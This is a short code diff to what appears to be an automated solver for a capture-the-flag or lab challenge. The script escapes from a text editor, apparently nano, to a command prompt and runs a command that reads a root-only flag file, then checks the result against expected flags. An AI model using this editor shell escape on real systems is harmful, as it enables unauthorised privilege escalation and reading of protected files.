@@ -126,9 +126,7 @@ try:
         child.sendline(sadm_password)
         time.sleep(1.0)
 
-    child.sendcontrol("r")
-    child.expect(r"File to insert", timeout=12)
-    child.sendcontrol("x")
+    child.sendcontrol("t")
     child.expect(r"Command to execute:", timeout=12)
     child.sendline("id -u; cat /root/root_279e22f8.txt")
     child.expect(re.escape(FLAGS["root"]), timeout=12)
